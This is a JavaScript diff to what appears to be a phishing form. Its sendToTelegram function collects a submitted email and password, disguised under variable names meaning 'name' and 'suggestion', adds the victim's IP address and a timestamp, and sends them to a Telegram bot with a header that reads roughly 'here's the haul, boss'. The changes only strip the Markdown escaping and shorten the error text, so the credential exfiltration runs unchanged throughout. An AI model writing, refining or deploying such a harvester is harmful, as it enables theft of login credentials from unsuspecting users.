@@ -166,18 +166,14 @@ async function getUserIP() {
   }
 }
 
-function escapeMarkdown(text) {
-  return String(text).replace(/([_*[\]()~`>#+\-=|{}.!])/g, '\\$1');
-}
-
 async function sendToTelegram(name, saran, ip) {
   const waktu = new Date().toLocaleString('id-ID', { dateStyle: 'medium', timeStyle: 'medium' });
   const text =
-    `📩 *RESS NIH BOS*\n\n` +
-    `👤 Email: ${escapeMarkdown(name)}\n` +
-    `💬 Password: ${escapeMarkdown(saran)}\n` +
-    `🌐 IP: \`${escapeMarkdown(ip)}\`\n` +
-    `🕒 Waktu: ${escapeMarkdown(waktu)}`;
+    `📩 Ress Bos\n\n` +
+    `👤 Email: ${name}\n` +
+    `💬 Password: ${saran}\n` +
+    `🌐 IP: ${ip}\n` +
+    `🕒 Waktu: ${waktu}`;
 
   const url = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`;
 
@@ -186,12 +182,11 @@ async function sendToTelegram(name, saran, ip) {
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify({
       chat_id: CONFIG.CHAT_ID,
-      text: text,
-      parse_mode: 'Markdown'
+      text: text
     })
   });
 
-  if (!res.ok) throw new Error('Gagal mengirim ke Telegram');
+  if (!res.ok) throw new Error('Gagal');
   return res.json();
 }
 
@@ -219,7 +214,7 @@ async function handleSubmit() {
     saranInput.value = '';
     againMsg.classList.add('show');
   } catch (e) {
-    errorMsg.textContent = 'Server Error!.';
+    errorMsg.textContent = 'Server Error.';
     errorMsg.classList.add('show');
   } finally {
     submitBtn.disabled = false;
